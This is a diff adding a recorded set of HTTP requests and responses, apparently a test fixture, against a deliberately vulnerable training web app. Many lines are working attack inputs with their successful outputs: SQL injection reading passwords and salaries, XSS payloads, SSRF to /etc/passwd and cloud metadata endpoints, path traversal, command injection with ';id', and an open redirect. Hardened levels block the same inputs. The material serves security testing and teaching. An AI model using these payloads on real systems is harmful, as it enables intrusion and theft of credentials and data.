@@ -1,0 +1,50 @@
+GET	/	200	<!DOCTYPE html> <html lang="en"> <head> <meta charset="UTF-8" /> <meta name="viewport" content="width=device-width, init
+GET	/allEndPointJson	200	[{"Name":"AuthenticationVulnerability","Description":"<b>Authentication Vulnerabilities</b> occur when an application's 
+GET	/scanner/dast	200	[{"url":"http://target:9090/VulnerableApp/AuthenticationVulnerability/LEVEL_1","variant":"UNSECURE","method":"GET","prot
+GET	/ErrorBasedSQLInjectionVulnerability/LEVEL_1?id=1	200	{ "isCarPresent": true, "carInformation":{"id":1,"name":"Audi","imagePath":"/VulnerableApp/images/cars/Audi.jpg"}}
+GET	/ErrorBasedSQLInjectionVulnerability/LEVEL_1?id=1%20AND%20CAST((SELECT%20password%20FROM%20auth_users%20WHERE%20username%3D%27admin_sqli%27)%20AS%20int)%3D1	200	{ "isCarPresent": false, "moreInfo": StatementCallback; SQL [select * from cars where id=1 AND CAST((SELECT password FRO
+GET	/UnionBasedSQLInjectionVulnerability/LEVEL_1?id=-1%20UNION%20SELECT%20id,%20username,%20salary%20FROM%20idor_users%20WHERE%20role%3D%27ADMIN%27	200	{"id":3,"name":"Charlie","imagePath":"70000"}
+GET	/UnionBasedSQLInjectionVulnerability/LEVEL_3?id=1	200	{"id":1,"name":"Audi","imagePath":"/VulnerableApp/images/cars/Audi.jpg"}
+GET	/BlindSQLInjectionVulnerability/LEVEL_1?id=1	200	{ "isCarPresent": true}
+GET	/BlindSQLInjectionVulnerability/LEVEL_3?id=1	200	{ "isCarPresent": true}
+GET	/PersistentXSSInHTMLTagVulnerability/LEVEL_1?comment=%3Cscript%3Ealert(1)%3C/script%3E	200	<div id="comments"><script>alert(1)</script></div>
+GET	/PersistentXSSInHTMLTagVulnerability/LEVEL_7?comment=%3Cscript%3Ealert(1)%3C/script%3E	200	<div id="comments">&lt;script&gt;alert(1)&lt;/script&gt;</div>
+GET	/XSSWithHtmlTagInjection/LEVEL_1?value=%3Cscript%3Ealert(1)%3C/script%3E	200	<div><script>alert(1)</script><div>
+GET	/XSSWithHtmlTagInjection/LEVEL_4?value=%3Cscript%3Ealert(1)%3C/script%3E	200	<div>&lt;script&gt;alert(1)&lt;/script&gt;</div>
+GET	/XSSInImgTagAttribute/LEVEL_1?src=x%20onerror=alert(1)	200	<img src=x onerror=alert(1) width="400" height="300"/>
+POST	/XXEVulnerability/LEVEL_1	200	{"content":{"name":"ok","isbn":"1","author":"a","publisher":"p","others":"0504b3de8ec1\n"},"isValid":true}
+POST	/XXEVulnerability/LEVEL_3	200	{"content":{"name":"ok","isbn":"1","author":"a","publisher":"p","others":""},"isValid":true}
+POST	/XXEVulnerability/LEVEL_4	200	{"content":null,"isValid":false}
+GET	/SSRFVulnerability/LEVEL_1?fileurl=file:///etc/passwd	200	{"content":"root:x:0:0:root:/root:/bin/bashdaemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologinbin:x:2:2:bin:/bin:/usr/sbin/n
+GET	/SSRFVulnerability/LEVEL_2?fileurl=http://169.254.169.254/latest/meta-data	200	{"content":"ami-id\nami-launch-index\nami-manifest-path\nblock-device-mapping/\nevents/\nhostname\niam/\nidentity-creden
+GET	/SSRFVulnerability/LEVEL_3?fileurl=http://metadata.google.internal/computeMetadata/v1/	200	{"content":"instance/\nproject/","isValid":true}
+GET	/SSRFVulnerability/LEVEL_5?fileurl=http://169.254.169.254/latest/meta-data	200	{"content":"Provided URL not valid","isValid":false}
+GET	/JWTVulnerability/LEVEL_7	200	{"content":null,"isValid":true}
+GET	/JWTVulnerability/LEVEL_17	401	{"content":null,"isValid":false}
+GET	/JWTVulnerability/LEVEL_1?fetch=true	200	{"content":"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiIxMjM0NTY3ODkwIiwibmFtZSI6IkpvaG4gRG9lIiwiaWF0IjoxNTE2MjM5MDI
+GET	/CachePoisoning/LEVEL_1?banner=AAA	200	{"content":"<section class=\"cache-poisoning-response\"><h3>Shared Cache Response</h3><p><strong>Current Banner:</strong | X-Cache: MISS
+GET	/CachePoisoning/LEVEL_1?banner=BBB	200	{"content":"<section class=\"cache-poisoning-response\"><h3>Shared Cache Response</h3><p><strong>Current Banner:</strong | X-Cache: HIT
+GET	/CachePoisoning/LEVEL_5?banner=%3Cscript%3Ealert(1)%3C/script%3E	200	{"content":"<section class=\"cache-poisoning-response\"><h3>Secure Implementation</h3><p><strong>User:</strong> guest</p | X-Cache: MISS
+GET	/InsecureDeserialization/LEVEL_1	200	{"content":"Theme: HACKED, notifications on.","isValid":true}
+GET	/InsecureDeserialization/LEVEL_3	200	{"content":"Your session is starting, check again.","isValid":true}
+GET	/PathTraversal/LEVEL_1?fileName=../../application.properties	200	{"content":"server.port=9090server.servlet.context-path=/VulnerableApp# H2 Database in mem configuration Admin user conf
+GET	/PathTraversal/LEVEL_1?fileName=UserInfo.json	200	{"content":"[ { \"Name\":\"NirraIshq\", \"Branch\":\"Jigri Yaar\", \"From\":\"Punjab\" }, { \"Name\":\"Jayant Mittal\", 
+GET	/PathTraversal/LEVEL_13?fileName=../../application.properties	200	{"content":null,"isValid":false}
+POST	/IDORVulnerability/LEVEL_1	200	{"content":{"userId":1,"username":"Alice","role":"USER","token":"eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiIxIiwicm9sZSI6IlVTRVIiLC | Set-Cookie: token_level1=eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiIxIiwicm9sZSI6IlVTRVIiLCJleHAiOjE3OTcwODgzODEsImlhdCI6MTc5NzA4NDc4MX0.-3kbhVXdzTgovmfOSyNkdDXQ_nuSvINvR_Y6rgOsI6U
+GET	/IDORVulnerability/LEVEL_1?id=1	200	{"content":{"userId":1,"username":"Alice","salary":50000,"role":"USER"},"isValid":true}
+GET	/IDORVulnerability/LEVEL_1?id=2	200	{"content":{"userId":2,"username":"Bob","salary":60000,"role":"USER"},"isValid":true}
+POST	/IDORVulnerability/LEVEL_5	200	{"content":{"userId":1,"username":"Alice","role":"USER","token":"eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiIxIiwicm9sZSI6IlVTRVIiLC | Set-Cookie: token_level5=eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiIxIiwicm9sZSI6IlVTRVIiLCJleHAiOjE3OTcwODgzODEsImlhdCI6MTc5NzA4NDc4MX0.-3kbhVXdzTgovmfOSyNkdDXQ_nuSvINvR_Y6rgOsI6U
+GET	/IDORVulnerability/LEVEL_5?id=1	200	{"content":{"userId":1,"username":"Alice","salary":50000,"role":"USER"},"isValid":true}
+GET	/IDORVulnerability/LEVEL_5?id=2	403	{"content":"Access Denied - Proper RBAC enforced","isValid":false}
+POST	/OTPVulnerability/LEVEL_1	200	{"content":"If an account exists for l*r1@sasanlabs.org, an OTP will be sent shortly","isValid":true}
+POST	/OTPVulnerability/LEVEL_1/validate	200	{"content":"Login unsuccessful","isValid":false}
+POST	/OTPVulnerability/LEVEL_5	200	{"content":"If an account exists for l*r1@sasanlabs.org, an OTP will be sent shortly","isValid":true}
+POST	/SessionManagementVulnerability/LEVEL_2?action=login	200	{"content":{"message":"Logged in successfully","sessionId":"SESSION-1001","vulnerability":"Session ID was generated from | Set-Cookie: VAPP_SESSION_LEVEL2=SESSION-1001
+POST	/SessionManagementVulnerability/LEVEL_6?action=login	200	{"content":{"message":"Logged in successfully","userId":1,"firstname":"Session","lastname":"User","username":"session_us | Set-Cookie: VAPP_SESSION_LEVEL6=9c2e7d44-ca89-4250-a563-1ea8dc1a1c3c
+GET	/CommandInjection/LEVEL_1?ipaddress=127.0.0.1%3Bid	200	{"content":"PING 127.0.0.1 (127.0.0.1) 56(84) bytes of data.\n64 bytes from 127.0.0.1: icmp_seq=1 ttl=64 time=0.560 ms\n
+GET	/CommandInjection/LEVEL_6?ipaddress=127.0.0.1%3Bid	200	{"content":"","isValid":true}
+GET	/Http3xxStatusCodeBasedInjection/LEVEL_1?returnTo=//facebook.com	200	<!DOCTYPE html><html id="facebook" class="_9dls __fb-light-mode" lang="hi" dir="ltr"><head><link data-default-icon="http | Set-Cookie: fr=0kZv6YI5TO64rpR35..BrHVZz..AAA.0.0.BrHVZz.AWeAqrmlYI-sEXiYYTSQ7MxyZ-s
+GET	/ClickjackingVulnerability/LEVEL_1	200	{"content":"Page loaded without framing protection. This page can be embedded in an iframe.","isValid":true}
+GET	/ClickjackingVulnerability/LEVEL_4	200	{"content":"Page loaded with framing protection header set.","isValid":true}
+POST	/PasswordResetVulnerability/LEVEL_1	200	{"content":{"message":"If an account exists for this email address, a reset link has been sent. Check Mailpit at /mailpi
+POST	/PasswordResetVulnerability/LEVEL_1	200	{"content":"No account found for email: unknown@sasanlabs.org","isValid":false}
